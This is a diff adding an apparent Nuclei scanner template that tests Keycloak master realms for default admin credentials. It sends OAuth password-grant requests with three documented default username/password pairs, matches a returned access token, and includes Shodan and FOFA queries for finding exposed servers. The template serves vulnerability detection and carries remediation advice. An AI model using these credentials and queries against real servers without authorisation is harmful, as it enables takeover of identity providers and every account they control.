@@ -1,0 +1,68 @@
+id: keycloak-default-login
+
+info:
+  name: Keycloak Master Realm - Default Login
+  author: pdneo
+  severity: high
+  description: |
+    Keycloak accepts a documented bootstrap admin credential pair for the master realm through the public admin-cli client (OAuth 2.0 password grant): admin/admin from Keycloak's Docker and Kubernetes getting-started guides, admin/change_me from the container guide, or user/bitnami, the default of the Bitnami Keycloak image. The master realm admin controls every realm, client secret and user of the identity provider.
+  remediation: |
+    Change the master realm admin password (or replace the bootstrap admin with a permanent admin account and delete it), and do not expose the master realm or the admin console to the internet.
+  reference:
+    - https://www.keycloak.org/getting-started/getting-started-docker
+    - https://www.keycloak.org/server/containers
+    - https://github.com/keycloak/keycloak-quickstarts/blob/main/kubernetes/keycloak.yaml
+    - https://github.com/bitnami/containers/blob/f6dedd4e2ad6bd2e40bfee30b816e9ed582d5691/bitnami/keycloak/README.md
+  classification:
+    cpe: cpe:2.3:a:redhat:keycloak:*:*:*:*:*:*:*:*
+  metadata:
+    max-request: 6
+    vendor: redhat
+    product: keycloak
+    shodan-query:
+      - http.favicon.hash:-1105083093
+      - http.title:"keycloak"
+    fofa-query:
+      - icon_hash=-1105083093
+      - body="keycloak"
+  tags: default-login,keycloak,redhat
+
+http:
+  - raw:
+      - |
+        POST /realms/master/protocol/openid-connect/token HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/x-www-form-urlencoded
+        Accept: application/json
+
+        grant_type=password&client_id=admin-cli&username={{username}}&password={{password}}
+
+      - |
+        POST /auth/realms/master/protocol/openid-connect/token HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/x-www-form-urlencoded
+        Accept: application/json
+
+        grant_type=password&client_id=admin-cli&username={{username}}&password={{password}}
+
+    attack: pitchfork
+    payloads:
+      username:
+        - admin
+        - admin
+        - user
+      password:
+        - admin
+        - change_me
+        - bitnami
+    stop-at-first-match: true
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'status_code == 200'
+          - 'contains(content_type, "application/json")'
+          - 'regex("\"access_token\":\"[A-Za-z0-9_-]+\\.[A-Za-z0-9_-]+\\.", body)'
+          - 'regex("(?i)\"token_type\":\"bearer\"", body)'
+          - 'contains(body, "\"not-before-policy\":")'
+        condition: and
